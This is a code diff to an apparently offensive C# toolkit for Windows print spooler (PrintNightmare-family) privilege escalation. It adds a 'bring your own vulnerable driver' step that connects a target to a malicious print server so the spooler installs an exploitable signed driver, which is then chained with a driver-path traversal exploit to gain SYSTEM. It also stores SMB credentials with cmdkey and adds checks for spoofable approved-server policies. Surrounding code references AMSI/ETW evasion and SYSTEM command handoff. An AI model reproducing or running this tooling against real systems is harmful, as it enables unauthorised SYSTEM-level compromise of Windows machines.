@@ -61,6 +61,9 @@ class SpoolKit
     [DllImport("winspool.drv", CharSet = CharSet.Unicode, SetLastError = true)]
     static extern bool DeletePrinter(IntPtr hPrinter);
 
+    [DllImport("winspool.drv", CharSet = CharSet.Unicode, SetLastError = true)]
+    static extern bool AddPrinterConnection(string pName);   // pName = "\\server\share"
+
     const uint APD_COPY_ALL_FILES = 0x00000004;
     const uint APD_COPY_FROM_DIRECTORY = 0x00000010;
     const uint APD_EXTRA = 0x00008000;          // extra flag used by the canonical PoC
@@ -96,6 +99,12 @@ EXPLOITATION VECTORS  (--exploit <vector>)
              pre-Feb-2022 build (Server 2022 < 20348.500, Win10 21H2 < 19044.1526,
              Server 2019 < 17763.2458). Detect-only on patched builds.
   all        Try classic -> gdl -> spoolfool in order; stop at the first SYSTEM.
+
+BYOVD DELIVERY (bring your own vulnerable driver — target-side step)
+  --byovd <\\server\share>   connect to a malicious print server's shared printer so the
+              spooler downloads+installs its vulnerable driver (Concealed Position style:
+              Lexmark / Canon TR150 / Ricoh PCL6). Chain with --exploit gdl to exploit it.
+  --byovd-creds user:pass    store SMB creds (cmdkey) for the --byovd connection.
 
 HANDOFF (run as SYSTEM after exploitation)
   --command <cmd>    command to run as SYSTEM (default: whoami /all)
@@ -210,6 +219,9 @@ NOTES
         int? restrictDriver = GetDword(PNP_PATH, "RestrictDriverInstallationToAdministrators");
         int? noWarning = GetDword(PNP_PATH, "NoWarningNoElevationOnInstall");
         int? updatePrompt = GetDword(PNP_PATH, "UpdatePromptSettings");
+        int? packageOnly = GetDword(PKG_PNP_PATH, "PackagePointAndPrintOnly");
+        int? pnpServerList = GetDword(PKG_PNP_PATH, "PackagePointAndPrintServerList");
+        var approvedServers = GetApprovedServers();
         int? enableLua = GetDword(@"SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System", "EnableLUA");
         var drivers = GetPrinterDrivers();   // for BYOVD / GDL detection
 
@@ -222,6 +234,11 @@ NOTES
         Say($"    RestrictDriverInstallationToAdministrators = {Fmt(restrictDriver)}");
         Say($"    NoWarningNoElevationOnInstall              = {Fmt(noWarning)}");
         Say($"    UpdatePromptSettings                       = {Fmt(updatePrompt)}");
+        Say("  Package Point-and-Print policy:");
+        Say($"    PackagePointAndPrintOnly                   = {Fmt(packageOnly)}");
+        Say($"    PackagePointAndPrintServerList             = {Fmt(pnpServerList)}");
+        if (approvedServers.Count > 0)
+            Say($"    Approved servers                           = {string.Join(", ", approvedServers)}");
         if (drivers.Count > 0)
         {
             Say("  Installed printer drivers:");
@@ -257,15 +274,37 @@ NOTES
         rows.Add(new Row("B1", "Config DLL-load (Point&Print)", "—", b1Verdict,
             $"Restrict={Fmt(restrictDriver)} NoWarning={Fmt(noWarning)} UpdatePrompt={Fmt(updatePrompt)}"));
 
-        rows.Add(new Row("B5", "MITM / approved-server spoof", "—",
-            nonAdminInstall ? "VULNERABLE (detect-only; network attack)" : "not-vulnerable",
-            "local scan only; approved-server list is a GPO"));
+        // ---- MITM / approved-server spoof (itm4n "PrintNightmare is not Over Yet") ----
+        string b5Verdict, b5Evidence;
+        if (!nonAdminInstall)
+        {
+            b5Verdict = "not-vulnerable";
+            b5Evidence = $"Restrict={Fmt(restrictDriver)} (drivers admin-only)";
+        }
+        else if (pnpServerList == 1 && approvedServers.Count > 0)
+        {
+            b5Verdict = "VULNERABLE (MITM: approved-server list is DNS-spoofable)";
+            b5Evidence = "approved servers [" + string.Join(", ", approvedServers) + "] bypassable via DNS spoofing (network attack, detect-only)";
+        }
+        else if (pnpServerList == 1)
+        {
+            b5Verdict = "VULNERABLE (MITM: approved-server policy set but list empty)";
+            b5Evidence = "PackagePointAndPrintServerList=1 but no servers listed (detect-only)";
+        }
+        else
+        {
+            b5Verdict = "VULNERABLE (detect-only; network attack)";
+            b5Evidence = "Restrict=0 with no package-PnP server restriction";
+        }
+        rows.Add(new Row("B5", "MITM / approved-server spoof", "—", b5Verdict, b5Evidence));
 
         // BYOVD / GDL: exploitable if a known-vulnerable driver is present
-        bool vulnDriver = HasVulnerableDriver(drivers);
-        rows.Add(new Row("B3/B4", "BYOVD / GDL traversal", "CVE-2021-35449",
-            vulnDriver ? "EXPLOITABLE (vulnerable driver present)" : "not-vulnerable (no known-vulnerable driver)",
-            vulnDriver ? "a known-vulnerable signed driver is installed" : "no Lexmark/Concealed-Position driver found"));
+        var vulnDrivers = GetVulnerableDrivers(drivers);
+        rows.Add(new Row("B3/B4", "BYOVD / GDL traversal", "CVE-2021-35449/38085/19363",
+            vulnDrivers.Count > 0 ? "EXPLOITABLE (vulnerable driver present)" : "not-vulnerable (no known-vulnerable driver)",
+            vulnDrivers.Count > 0
+                ? "installed: " + string.Join(", ", vulnDrivers)
+                : "no Concealed-Position driver found (Lexmark / Canon TR150 / Ricoh PCL6)"));
 
         PrintTable(rows);
 
@@ -293,6 +332,14 @@ NOTES
         // ---- Evasion (AMSI/ETW) ----
         if (opts.Evasion)
             ApplyEvasion();
+
+        // ---- BYOVD remote delivery (target-side: pull a vulnerable driver) ----
+        if (opts.Byovd != null)
+        {
+            Say("=== BYOVD remote delivery ===");
+            ByovdDelivery(opts.Byovd, opts.ByovdCreds);
+            Say("");
+        }
 
         // ---- Exploitation ----
         if (opts.Exploit != null)
@@ -689,7 +736,7 @@ NOTES
             var sb = new System.Text.StringBuilder(1024);
             int n = 0;
             GetPrinterDriverDirectory(null, null, 1, sb, 1024, ref n);
-            string driverDir = sb.ToString().TrimEnd('\\') + "\\";
+            string driverDir = sb.ToString().TrimEnd(new char[] { '\\' }) + "\\";
             targetDir = Path.Combine(driverDir, subdir);
             string linkDir = @"\\localhost\C$\" + Path.Combine(baseDir, subdir).Substring(3);
             string targetDll = Path.Combine(targetDir, Path.GetFileName(PayloadPath));
@@ -855,6 +902,58 @@ NOTES
         return true;
     }
 
+    // ---- BYOVD remote delivery (itm4n "Package Point and Print", target-side step) ----
+    // Connects to a malicious print server's shared printer so the spooler downloads
+    // and installs its vulnerable driver. Chain with `--exploit gdl` afterwards.
+    static bool ByovdDelivery(string serverShare, string creds)
+    {
+        try
+        {
+            // strip leading backslashes and split host from share
+            string target = serverShare.TrimStart(new char[] { '\\' });
+            int slash = target.IndexOf('\\');
+            string host = slash > 0 ? target.Substring(0, slash) : target;
+
+            if (!string.IsNullOrEmpty(creds))
+            {
+                var p = creds.Split(new char[] { ':' }, 2);
+                string u = p[0], pw = p.Length > 1 ? p[1] : "";
+                var psi = new System.Diagnostics.ProcessStartInfo("cmd.exe",
+                    "/c cmdkey /add:" + host + " /user:" + u + " /pass:" + pw);
+                psi.CreateNoWindow = true;
+                psi.UseShellExecute = false;
+                var cp = System.Diagnostics.Process.Start(psi);
+                cp.WaitForExit(10000);
+                Say($"  [*] stored credentials for {host} (cmdkey)");
+            }
+
+            Say($"  [*] adding remote printer: {serverShare}");
+            bool ok = AddPrinterConnection(serverShare);
+            int err = Marshal.GetLastWin32Error();
+            if (ok)
+                Say($"  [+] remote printer installed: {serverShare} (driver pulled)");
+            else
+                Say($"  [-] AddPrinterConnection failed, GetLastError=0x{err:X8}");
+
+            if (!string.IsNullOrEmpty(creds))
+            {
+                try
+                {
+                    var psi = new System.Diagnostics.ProcessStartInfo("cmd.exe", "/c cmdkey /delete:" + host);
+                    psi.CreateNoWindow = true; psi.UseShellExecute = false;
+                    System.Diagnostics.Process.Start(psi).WaitForExit(5000);
+                }
+                catch { }
+            }
+            return ok;
+        }
+        catch (Exception e)
+        {
+            Say($"[!] BYOVD delivery failed: {e.Message}");
+            return false;
+        }
+    }
+
     // =====================================================================
     // Evasion (AMSI/ETW patch, in-process — lab-grade; see notes)
     // =====================================================================
@@ -975,6 +1074,28 @@ NOTES
     // =====================================================================
 
     const string PNP_PATH = @"SOFTWARE\Policies\Microsoft\Windows NT\Printers\PointAndPrint";
+    const string PKG_PNP_PATH = @"SOFTWARE\Policies\Microsoft\Windows NT\Printers\PackagePointAndPrint";
+
+    // Approved "Package Point and Print" servers (ListofServers subkey: "1","2",... REG_SZ).
+    static List<string> GetApprovedServers()
+    {
+        var servers = new List<string>();
+        try
+        {
+            using (var key = Registry.LocalMachine.OpenSubKey(PKG_PNP_PATH + @"\ListofServers"))
+            {
+                if (key != null)
+                    foreach (var n in key.GetValueNames())
+                    {
+                        var v = key.GetValue(n);
+                        if (v != null && !string.IsNullOrEmpty(v.ToString()))
+                            servers.Add(v.ToString());
+                    }
+            }
+        }
+        catch { }
+        return servers;
+    }
 
     class Row { public string Id, Primitive, Cve, Verdict, Evidence;
         public Row(string i, string p, string c, string v, string e) { Id=i; Primitive=p; Cve=c; Verdict=v; Evidence=e; } }
@@ -1042,9 +1163,13 @@ NOTES
         int i; return int.TryParse(v.ToString(), out i) ? i : (int?)null;
     }
 
-    // Known-vulnerable signed printer drivers used in BYOVD / Concealed Position chains.
+    // Known-vulnerable signed printer drivers used in BYOVD / Concealed Position chains
+    // (jacob-baines/concealed_position). Each maps to a driver name as it appears in
+    // Get-PrinterDriver / the spooler registry.
     static readonly string[] VULN_DRIVERS = {
-        "Lexmark Universal v2",   // ACIDDAMAGE / CVE-2021-35449
+        "Lexmark Universal v2",           // ACIDDAMAGE   / CVE-2021-35449 (GDL traversal)
+        "Canon TR150 series",             // RADIANTDAMAGE / CVE-2021-38085 (DLL race)
+        "PCL6 Driver for Universal Print",// POISONDAMAGE  / CVE-2019-19363 (Ricoh, DLL race)
     };
 
     static List<string> GetPrinterDrivers()
@@ -1067,13 +1192,18 @@ NOTES
         return names;
     }
 
-    static bool HasVulnerableDriver(List<string> drivers)
+    // Return the installed drivers that match a known-vulnerable BYOVD driver.
+    static List<string> GetVulnerableDrivers(List<string> drivers)
     {
+        var found = new List<string>();
         foreach (var d in drivers)
             foreach (var v in VULN_DRIVERS)
                 if (d.IndexOf(v, StringComparison.OrdinalIgnoreCase) >= 0)
-                    return true;
-        return false;
+                {
+                    found.Add(v);
+                    break;
+                }
+        return found;
     }
 
     // The path of an already-installed printer driver's main DLL (needed as a
@@ -1262,6 +1392,8 @@ NOTES
         public string Beacon;    // path or null
         public string AddUser;   // "user:pass" or null
         public string Scan;      // CIDR for remote detection (null = none)
+        public string Byovd;     // "\\server\share" remote printer (BYOVD delivery)
+        public string ByovdCreds; // "user:pass" for the SMB connection
     }
 
     static Opts ParseArgs(string[] a)
@@ -1291,6 +1423,12 @@ NOTES
                     break;
                 case "--scan":
                     if (i + 1 < a.Length) o.Scan = a[++i];
+                    break;
+                case "--byovd":
+                    if (i + 1 < a.Length) o.Byovd = a[++i];
+                    break;
+                case "--byovd-creds":
+                    if (i + 1 < a.Length) o.ByovdCreds = a[++i];
                     break;
                 case "--exploit":
                     if (i + 1 < a.Length) o.Exploit = a[++i];
